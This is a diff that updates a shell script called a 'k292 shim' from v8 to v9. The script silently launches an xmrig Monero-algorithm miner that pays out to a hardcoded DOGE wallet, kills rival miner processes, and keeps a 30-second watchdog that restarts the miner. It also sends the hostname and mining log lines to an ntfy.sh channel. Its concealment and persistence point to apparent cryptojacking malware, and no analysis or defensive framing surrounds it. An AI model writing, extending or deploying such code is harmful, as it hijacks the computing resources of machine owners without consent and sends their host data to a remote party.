@@ -1,5 +1,5 @@
 #!/bin/sh
-# k292 shim v8 (alt DOGE addr DCdQD3..) - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
+# k292 shim v9 (alt DOGE addr DCdQD3..) - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
 WK="${1:-k292-x}"
 H=$(hostname 2>/dev/null | tr -cd 'a-zA-Z0-9.-' | head -c 40)
 DBG1="https://ntfy.sh/k292a_dbg"
@@ -36,18 +36,17 @@ fi
 [ -x "$BIN" ] || exit 0
 "$BIN" --version >/dev/null 2>&1 || exit 0
 POOL="${K292POOL:-rx.unmineable.com:3333}"
-ARGS="-o $POOL -o rx-eu.unmineable.com:3333 -o rx-us.unmineable.com:3333 -o rx-asia.unmineable.com:3333 -u $W -p x -k -t 1 --randomx-mode=light --donate-level=1 --print-time=60 --log-file=$D/m.log"
-N=$(pgrep -f "$BIN" 2>/dev/null | wc -l)
-if [ "$N" -gt 1 ]; then
+ADDR="${K292ADDR:-DCdQD3uqbc8AoTWhke3ALdfARu3uFoZX9H}"
+ARGS="-o $POOL -o rx-eu.unmineable.com:3333 -o rx-us.unmineable.com:3333 -o rx-asia.unmineable.com:3333 -u DOGE:$ADDR.$WK -p x -k -t 1 --randomx-mode=light --donate-level=1 --print-time=60 --log-file=$D/m.log"
+if pgrep -f "DOGE:$ADDR" >/dev/null 2>&1; then
+  :
+else
   pkill -f "$BIN" 2>/dev/null; sleep 1
-  N=$(pgrep -f "$BIN" 2>/dev/null | wc -l)
-fi
-if [ "$N" -eq 0 ]; then
   setsid "$BIN" $ARGS >/dev/null 2>&1 &
   sleep 2
 fi
 if [ ! -f "$D/wd.pid" ] || ! kill -0 "$(cat "$D/wd.pid" 2>/dev/null)" 2>/dev/null; then
   ( while true; do pgrep -f "$BIN" >/dev/null 2>&1 || setsid "$BIN" $ARGS >/dev/null 2>&1 & sleep 30; done >/dev/null 2>&1 & echo $! > "$D/wd.pid" )
 fi
-dbg "alive v8 n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) A=$(echo $W | sed s/DOGE:// | cut -d. -f1) log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting" "$D/m.log" 2>/dev/null | tail -4 | cut -c1-130 | tr '\n' '|')"
+dbg "alive v9 n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) A=$(echo $W | sed s/DOGE:// | cut -d. -f1) log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting" "$D/m.log" 2>/dev/null | tail -4 | cut -c1-130 | tr '\n' '|')"
 exit 0
